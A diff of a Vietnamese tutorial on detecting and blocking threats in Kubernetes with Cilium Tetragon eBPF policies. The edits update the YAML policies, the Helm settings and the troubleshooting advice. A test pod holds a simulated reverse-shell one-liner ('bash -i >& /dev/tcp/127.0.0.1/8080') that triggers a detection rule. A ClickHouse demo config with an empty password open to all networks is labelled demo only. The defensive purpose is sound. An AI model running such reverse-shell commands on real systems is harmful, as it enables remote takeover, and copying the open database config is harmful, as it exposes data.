@@ -2,7 +2,7 @@
 title: "Quan sát bảo mật eBPF với Cilium Tetragon: Thực thi runtime theo thời gian thực trong Kubernetes"
 images: ['/static/images/ebpf-cilium-tetragon-kubernetes-security.webp']
 date: '2026-10-04'
-lastUpdated: '2026-10-04'
+lastUpdated: '2026-12-19'
 tags: ["kubernetes", "security", "devops", "cloud", "ebpf"]
 category: Tech
 draft: false
@@ -21,7 +21,7 @@ Bảo mật thời gian chạy của Kubernetes đòi hỏi khả năng hiển t
 
 eBPF cho phép thực thi các chương trình được đóng hộp cát trong nhân Linux, được kích hoạt bởi nhiều sự kiện khác nhau như syscall, sự kiện mạng và điểm theo dõi kernel. Điều này cung cấp một điểm thuận lợi vô song để giám sát và thực thi bảo mật. Không giống như các tác nhân không gian người dùng, các chương trình eBPF hoạt động trực tiếp trong kernel, quan sát các sự kiện trước khi chúng được xử lý bởi các ứng dụng người dùng, do đó mang lại:
 
-1.  **Không có độ trễ không gian người dùng:** Các sự kiện được thu thập và xử lý trong kernel, loại bỏ việc chuyển đổi ngữ cảnh và sao chép dữ liệu sang không gian người dùng để phân tích ban đầu.
+1.  **Độ trễ không gian người dùng tối thiểu:** Các sự kiện được thu thập và lọc ngay trong kernel, loại bỏ việc chuyển đổi ngữ cảnh và sao chép dữ liệu không cần thiết sang không gian người dùng để đánh giá chính sách ban đầu.
 2.  **Khả năng chống giả mạo:** Các chương trình eBPF được tải vào kernel và khó bị các tiến trình không gian người dùng bị xâm nhập vô hiệu hóa hoặc né tránh.
 3.  **Khả năng hiển thị chi tiết:** Truy cập vào các đối số syscall thô, ngữ cảnh tiến trình và siêu dữ liệu mạng cung cấp thông tin chi tiết về hành vi thời gian chạy.
 4.  **Thực thi động:** Các chương trình eBPF có thể sửa đổi giá trị trả về của syscall, chặn các hoạt động hoặc chèn lỗi, cho phép thực thi theo thời gian thực.
@@ -72,12 +72,11 @@ helm repo add cilium https://helm.cilium.io/
 helm repo update
 
 # Install Tetragon
-# Ensure your kernel headers are available on nodes for eBPF compilation.
-# For GKE, AKS, EKS, this is typically handled. For custom kernels, you might need to install them.
+# Tetragon ships CO-RE eBPF bytecode and relies on kernel BTF (/sys/kernel/btf/vmlinux)
+# rather than requiring kernel headers on every node.
 helm install tetragon cilium/tetragon --namespace kube-system \
-  --set tetragon.exporter.stdout.enabled=true \
-  --set tetragon.exporter.otlp.url="grpc://otel-collector.observability.svc.cluster.local:4317" \
-  --set tetragon.exporter.otlp.enabled=false # We'll enable this later for ClickHouse
+  --set tetragon.exportFilename=tetragon.log \
+  --set tetragon.enableProcessCred=true
 ```
 
 Xác minh việc triển khai:
@@ -94,7 +93,7 @@ Bạn sẽ thấy các pod tác nhân Tetragon đang chạy trên mỗi node.
 
 ### Ví dụ 1: Phát hiện truy cập tệp nhạy cảm (`/etc/shadow`)
 
-Chính sách này theo dõi các syscall `openat` và đặc biệt tìm kiếm các nỗ lực mở `/etc/shadow`.
+Chính sách này gắn vào LSM hook `security_file_open` của kernel (tránh race condition TOCTOU và phân giải đường dẫn chuẩn đầy đủ) để phát hiện các nỗ lực mở `/etc/shadow`.
 
 ```yaml
 # sensitive-file-access.yaml
@@ -104,29 +103,25 @@ metadata:
   name: detect-shadow-access
 spec:
   kprobes:
-  - call: "openat"
+  - call: "security_file_open"
+    syscall: false
     args:
     - index: 0
-      type: "int" # dirfd
-    - index: 1
-      type: "string" # pathname
-    - index: 2
-      type: "int" # flags
-    - index: 3
-      type: "int" # mode
+      type: "file" # struct file * (resolved to canonical path)
     selectors:
     - matchArgs:
-      - index: 1
+      - index: 0
         operator: "Equal"
         values:
         - "/etc/shadow"
       matchPIDs:
-      - operator: NotEqual
+      - operator: NotIn
         followForks: true
         isNamespacePID: true
         values:
         - 1 # Exclude PID 1 (init process) to reduce noise
-    action: "Follow" # Log the event
+      matchActions:
+      - action: Post # Emit event to export stream
 ```
 
 Áp dụng chính sách:
@@ -183,16 +178,15 @@ metadata:
   name: detect-reverse-shell-exec
 spec:
   kprobes:
-  - call: "execve"
+  - call: "sys_execve"
+    syscall: true
     args:
     - index: 0
       type: "string" # filename
-    - index: 1
-      type: "string[]" # argv
     selectors:
     - matchArgs:
       - index: 0
-        operator: "In"
+        operator: "Equal"
         values:
         - "/bin/bash"
         - "/bin/sh"
@@ -204,12 +198,13 @@ spec:
         - "/usr/bin/ruby"
         - "/usr/bin/zsh"
       matchPIDs:
-      - operator: NotEqual
+      - operator: NotIn
         followForks: true
         isNamespacePID: true
         values:
         - 1
-    action: "Follow"
+      matchActions:
+      - action: Post
 ```
 
 Áp dụng chính sách:
@@ -228,8 +223,8 @@ metadata:
   name: reverse-shell-test
 spec:
   containers:
-  - name: busybox
-    image: busybox
+  - name: shell-test
+    image: debian:stable-slim
     command: ["sh", "-c", "bash -i >& /dev/tcp/127.0.0.1/8080 0>&1 || echo 'Simulated reverse shell'"]
   restartPolicy: Never
 ```
@@ -254,19 +249,14 @@ metadata:
   name: detect-host-path-access
 spec:
   kprobes:
-  - call: "openat"
+  - call: "security_file_open"
+    syscall: false
     args:
     - index: 0
-      type: "int"
-    - index: 1
-      type: "string"
-    - index: 2
-      type: "int"
-    - index: 3
-      type: "int"
+      type: "file"
     selectors:
     - matchArgs:
-      - index: 1
+      - index: 0
         operator: "Prefix"
         values:
         - "/host/proc"
@@ -277,12 +267,13 @@ spec:
         - "/host/root"
         - "/host/boot"
       matchPIDs:
-      - operator: NotEqual
+      - operator: NotIn
         followForks: true
         isNamespacePID: true
         values:
         - 1
-    action: "Follow"
+      matchActions:
+      - action: Post
 ```
 
 Áp dụng chính sách:
@@ -329,7 +320,7 @@ Ngoài việc ghi nhật ký đơn thuần, Tetragon có thể thực thi các c
 
 ### Ví dụ: Chặn truy cập tệp nhạy cảm
 
-Sửa đổi chính sách `detect-shadow-access` để chặn lệnh gọi `openat`.
+Sửa đổi chính sách `detect-shadow-access` để ghi đè giá trị trả về của `security_file_open` thành `-1` (`-EPERM`), chặn truy cập ngay trong kernel trước khi mở tệp hoàn tất.
 
 ```yaml
 # sensitive-file-access-block.yaml
@@ -339,32 +330,29 @@ metadata:
   name: block-shadow-access
 spec:
   kprobes:
-  - call: "openat"
+  - call: "security_file_open"
+    syscall: false
     args:
     - index: 0
-      type: "int"
-    - index: 1
-      type: "string"
-    - index: 2
-      type: "int"
-    - index: 3
-      type: "int"
+      type: "file"
     selectors:
     - matchArgs:
-      - index: 1
+      - index: 0
         operator: "Equal"
         values:
         - "/etc/shadow"
       matchPIDs:
-      - operator: NotEqual
+      - operator: NotIn
         followForks: true
         isNamespacePID: true
         values:
         - 1
-    action: "Override" # This will block the syscall
-    return:
-      isErr: true
-      value: 1 # EPERM (Operation not permitted)
+      matchActions:
+      - action: Override
+        argError: -1 # Returns -EPERM (Operation not permitted)
+  options:
+  - name: "disable-kprobe-multi"
+    value: "1"
 ```
 
 Áp dụng chính sách chặn (đảm bảo `detect-shadow-access` trước đó đã bị xóa hoặc cập nhật):
@@ -586,15 +574,15 @@ metadata:
   namespace: observability
 data:
   logging.xml: |
-    <yandex>
+    <clickhouse>
         <logger>
-            <level>trace</level>
+            <level>information</level>
             <log>/var/log/clickhouse-server/clickhouse-server.log</log>
             <errorlog>/var/log/clickhouse-server/clickhouse-server.err.log</log>
             <size_log>1000M</size_log>
             <count_log>10</count_log>
         </logger>
-    </yandex>
+    </clickhouse>
 ---
 apiVersion: v1
 kind: ConfigMap
@@ -603,9 +591,10 @@ metadata:
   namespace: observability
 data:
   users.xml: |
-    <yandex>
+    <clickhouse>
         <users>
             <default>
+                <!-- Demo only: configure a strong password secret and restricted CIDRs in production -->
                 <password></password>
                 <networks>
                     <ip>::/0</ip>
@@ -614,7 +603,7 @@ data:
                 <quota>default</quota>
             </default>
         </users>
-    </yandex>
+    </clickhouse>
 ```
 
 ```bash
@@ -647,15 +636,26 @@ SETTINGS index_granularity = 8192;
 "
 ```
 
-### 3. Cấu hình Tetragon để xuất sang OTLP
+### 3. Thu thập log JSON từ Tetragon qua OpenTelemetry Collector
 
-Cập nhật bản phát hành Helm của Tetragon để bật xuất OTLP:
+Tetragon xuất sự kiện JSON có cấu trúc ra stdout hoặc tệp log xoay vòng (không có cờ Helm tích hợp sẵn `tetragon.exporter.otlp`). Trong production, hãy triển khai OpenTelemetry Collector dạng DaemonSet với receiver `filelog` để đọc `/var/run/cilium/tetragon/tetragon.log` và đẩy dữ liệu theo lô sang Collector trung tâm / ClickHouse:
+
+```yaml
+# Example filelog receiver snippet for a node-level OTel Collector DaemonSet
+receivers:
+  filelog/tetragon:
+    include:
+      - /var/run/cilium/tetragon/tetragon.log
+    operators:
+      - type: json_parser
+```
+
+Đảm bảo Tetragon ghi log ra tệp export đó:
 
 ```bash
 helm upgrade tetragon cilium/tetragon --namespace kube-system \
-  --set tetragon.exporter.stdout.enabled=false \
-  --set tetragon.exporter.otlp.url="otel-collector.observability.svc.cluster.local:4317" \
-  --set tetragon.exporter.otlp.enabled=true
+  --set tetragon.exportFilename=tetragon.log \
+  --set tetragon.exportRateLimit=1000
 ```
 
 Bây giờ, hãy chạy lại các pod thử nghiệm của bạn. Các sự kiện sẽ chảy qua OpenTelemetry Collector đến ClickHouse. Bạn có thể truy vấn ClickHouse để xem dữ liệu:
@@ -712,7 +712,7 @@ Các số liệu này cung cấp thông tin chi tiết về tình trạng hoạt
 
 | Tính năng           | Tác nhân không gian người dùng truyền thống (ví dụ: Falco, OSSEC) | Cilium Tetragon (eBPF)                                |
 | :------------------ | :------------------------------------------------ | :---------------------------------------------------- |
-| **Cơ chế**          | `ptrace`, auditd, mô-đun kernel, hook không gian người dùng | Các chương trình eBPF được gắn vào tracepoint/kprobe kernel |
+| **Cơ chế**          | `ptrace`, auditd, mô-đun kernel, hoặc eBPF hiện đại (Falco `modern_ebpf`) | Các chương trình eBPF gắn vào tracepoint/kprobe/LSM hook của kernel |
 | **Độ trễ**          | Cao (chuyển đổi ngữ cảnh, sao chép dữ liệu)            | Gần bằng không (xử lý trong kernel)                      |
 | **Chi phí**         | CPU/bộ nhớ đáng kể                            | CPU/bộ nhớ tối thiểu                                    |
 | **Khả năng chống giả mạo** | Dễ bị tấn công không gian người dùng                  | Cao (cấp kernel, đóng hộp cát)                        |
@@ -723,17 +723,17 @@ Các số liệu này cung cấp thông tin chi tiết về tình trạng hoạt
 
 ## Các vấn đề và khắc phục sự cố trong sản xuất
 
-1.  **Không khớp tiêu đề Kernel:**
-    *   **Triệu chứng:** Các pod Tetragon không khởi động được, nhật ký hiển thị lỗi như "failed to load BPF program: kernel headers not found" hoặc "BPF compilation failed."
-    *   **Nguyên nhân:** Các chương trình eBPF được biên dịch dựa trên các tiêu đề của kernel đang chạy. Nếu các tiêu đề bị thiếu hoặc không khớp với phiên bản kernel, quá trình biên dịch sẽ thất bại.
-    *   **Khắc phục:** Đảm bảo các tiêu đề kernel được cài đặt trên tất cả các node và khớp với phiên bản kernel chính xác. Đối với các nhà cung cấp đám mây, điều này thường được quản lý, nhưng đối với các AMI tùy chỉnh hoặc tại chỗ, bạn có thể cần cài đặt `linux-headers-$(uname -r)` hoặc các gói tương tự. Một số bản phân phối yêu cầu `kernel-devel` hoặc `kernel-headers`.
+1.  **Thiếu dữ liệu BTF (tương thích CO-RE):**
+    *   **Triệu chứng:** Các pod Tetragon không khởi động được, nhật ký hiển thị lỗi liên quan đến BTF khi nạp chương trình BPF.
+    *   **Nguyên nhân:** Tetragon hiện đại sử dụng bytecode eBPF biên dịch sẵn CO-RE (Compile Once, Run Everywhere) thay vì biên dịch theo kernel headers lúc chạy. Nó cần BTF của kernel (`/sys/kernel/btf/vmlinux`) hoặc tệp BTF tương ứng với kernel của node.
+    *   **Khắc phục:** Xác minh `/sys/kernel/btf/vmlinux` tồn tại trên node (`CONFIG_DEBUG_INFO_BTF=y`). Trên các kernel cũ hoặc tùy chỉnh không có BTF tích hợp, hãy cung cấp tệp BTF tương ứng qua giá trị Helm `tetragon.btf` hoặc nâng cấp lên kernel hỗ trợ BTF (thường 5.8+ trên các bản phân phối phổ biến).
 
 2.  **Khối lượng sự kiện quá lớn:**
     *   **Triệu chứng:** Nhật ký Tetragon quá tải, bộ thu OTLP bị tồn đọng, việc nhập dữ liệu vào ClickHouse gặp khó khăn, sử dụng CPU/bộ nhớ cao trên các tác nhân Tetragon.
     *   **Nguyên nhân:** Các định nghĩa `TracingPolicy` quá rộng (ví dụ: theo dõi tất cả các lệnh gọi `openat` mà không có bộ lọc cụ thể) có thể tạo ra hàng triệu sự kiện mỗi giây.
     *   **Khắc phục:**
         *   **Tinh chỉnh chính sách:** Cụ thể hóa cao với `matchArgs`, `matchPIDs` và `matchNamespaces`. Sử dụng các toán tử `Prefix` hoặc `Suffix` khi thích hợp.
-        *   **Giới hạn tốc độ:** Tetragon có giới hạn tốc độ nội bộ. Cấu hình `tetragon.eventRateLimit` trong các giá trị Helm.
+        *   **Giới hạn tốc độ:** Tetragon có giới hạn tốc độ nội bộ. Cấu hình `tetragon.exportRateLimit` trong các giá trị Helm.
         *   **Gộp nhóm:** Đảm bảo bộ thu OTLP của bạn có cấu hình gộp nhóm thích hợp (bộ xử lý `batch`).
         *   **Lấy mẫu:** Đối với các sự kiện có khối lượng lớn, hãy xem xét lấy mẫu xác suất nếu không yêu cầu độ trung thực đầy đủ cho tất cả các sự kiện.
 
@@ -754,7 +754,7 @@ Các số liệu này cung cấp thông tin chi tiết về tình trạng hoạt
     *   **Nguyên nhân:** Chặn một syscall quan trọng mà một ứng dụng thực sự cần.
     *   **Khắc phục:**
         *   **Kiểm tra kỹ lưỡng:** Luôn kiểm tra các chính sách `Override` trong môi trường không sản xuất trước.
-        *   **Sử dụng `Follow` trước:** Bắt đầu với `action: Follow` để quan sát các sự kiện và đảm bảo chính sách của bạn chỉ khớp với hành vi độc hại.
+        *   **Sử dụng `Post` trước:** Bắt đầu với `matchActions: [{ action: Post }]` để quan sát các sự kiện và đảm bảo chính sách của bạn chỉ khớp với hành vi độc hại.
         *   **Danh sách trắng chi tiết:** Nếu một ứng dụng cần thực hiện một hành động nhạy cảm, hãy tạo một `TracingPolicy` cụ thể để đưa hành động chính xác đó vào danh sách trắng cho ứng dụng cụ thể đó (ví dụ: theo `podLabels` hoặc `containerName`).
 
 5.  **Tiêu thụ tài nguyên trên Control Plane (ClickHouse/Prometheus):**
@@ -780,10 +780,10 @@ Các số liệu này cung cấp thông tin chi tiết về tình trạng hoạt
     Tetragon, dựa trên eBPF, có chi phí tối thiểu. Các chương trình eBPF thực thi trực tiếp trong kernel, tránh chuyển đổi ngữ cảnh và sao chép dữ liệu sang không gian người dùng. Các điểm chuẩn thường cho thấy chi phí CPU một chữ số phần trăm, ngay cả dưới tải sự kiện cao, làm cho nó hiệu quả hơn đáng kể so với các tác nhân dựa trên `ptrace` hoặc không gian người dùng.
 
 2.  **Tetragon có thể chặn kết nối mạng không?**
-    Có, Tetragon có thể chặn kết nối mạng bằng cách ghi đè các syscall như `connect`, `bind` hoặc `accept`. Bạn có thể định nghĩa các quy tắc `TracingPolicy` để khớp với các IP đích, cổng hoặc ngữ cảnh tiến trình cụ thể và sau đó sử dụng `action: Override` để trả về lỗi (ví dụ: `EPERM`) cho tiến trình gọi.
+    Có, Tetragon có thể chặn kết nối mạng bằng cách ghi đè các hook/syscall như `security_socket_connect` hoặc `sys_connect`. Bạn có thể định nghĩa các quy tắc `TracingPolicy` để khớp với các IP đích, cổng hoặc ngữ cảnh tiến trình cụ thể và thêm `matchActions: [{ action: Override, argError: -1 }]` để trả về lỗi `-EPERM` cho tiến trình gọi.
 
 3.  **Tetragon so sánh với Falco như thế nào?**
-    Cả Falco và Tetragon đều cung cấp bảo mật thời gian chạy. Falco truyền thống sử dụng các mô-đun kernel (`falco-probe`) hoặc `ptrace` để móc vào các syscall và tạo ra các sự kiện dựa trên các quy tắc do người dùng định nghĩa. Tetragon độc quyền sử dụng eBPF. Tetragon thường cung cấp chi phí thấp hơn, kiểm soát chi tiết hơn đối với các đối số syscall và khả năng thực thi trực tiếp trong kernel (chặn/ghi đè syscall) mà khó đạt được hơn với kiến trúc truyền thống của Falco. Falco có một bộ quy tắc và cộng đồng rộng hơn, nhưng Tetragon đang nhanh chóng bắt kịp, đặc biệt đối với các trường hợp sử dụng gốc Kubernetes.
+    Cả Falco và Tetragon đều cung cấp bảo mật thời gian chạy. Falco trước đây dùng mô-đun kernel (`kmod`) và hiện mặc định dùng driver eBPF hiện đại (`modern_ebpf`) để thu thập sự kiện và đánh giá quy tắc. Tetragon độc quyền sử dụng eBPF và nhấn mạnh khả năng **thực thi đồng bộ ngay trong kernel** (chặn/ghi đè syscall hoặc gửi `SIGKILL` trước khi thao tác hoàn tất) cùng với quan sát qua CRD `TracingPolicy`. Falco có hệ sinh thái quy tắc rộng, còn Tetragon nổi trội về khả năng ngăn chặn gốc Kubernetes.
 
 4.  **Tetragon chỉ dành cho Kubernetes?**
     Mặc dù Tetragon được tích hợp sâu với Kubernetes (sử dụng CRD, ngữ cảnh pod/container), công nghệ eBPF cơ bản và tác nhân Tetragon có thể được triển khai trên bất kỳ máy chủ Linux nào để giám sát và thực thi các chính sách. Việc tích hợp Kubernetes chủ yếu cung cấp CRD `TracingPolicy` và làm phong phú các sự kiện với siêu dữ liệu Kubernetes.
@@ -815,7 +815,7 @@ Các số liệu này cung cấp thông tin chi tiết về tình trạng hoạt
         "Mặc dù eBPF giảm độ trễ cho các sự kiện mạng, nhưng nó vẫn gây ra độ trễ cao cho việc theo dõi syscall do sự phức tạp của việc phân tích cú pháp đối số trong kernel."
       ],
       "correctAnswer": 2,
-      "explanation": "Dưới 'eBPF cho Bảo mật Runtime: Lợi thế của Kernel', eBPF mang lại 'Chi phí độ trễ user-space bằng 0: Các sự kiện được thu thập và xử lý trong kernel, loại bỏ việc chuyển đổi ngữ cảnh và sao chép dữ liệu sang user-space để phân tích ban đầu.' Điều này trực tiếp giải quyết mối lo ngại về hiệu suất bằng cách giải thích cách hoạt động gốc kernel của eBPF giảm thiểu độ trễ so với các lựa chọn thay thế user-space."
+      "explanation": "Dưới 'eBPF cho Bảo mật Runtime: Lợi thế của Kernel', eBPF mang lại 'Độ trễ không gian người dùng tối thiểu: Các sự kiện được thu thập và lọc ngay trong kernel, loại bỏ việc chuyển đổi ngữ cảnh và sao chép dữ liệu không cần thiết sang không gian người dùng để đánh giá chính sách ban đầu.' Điều này trực tiếp giải quyết mối lo ngại về hiệu suất bằng cách giải thích cách hoạt động gốc kernel của eBPF giảm thiểu độ trễ so với các lựa chọn thay thế user-space."
     }
   ]
 } />
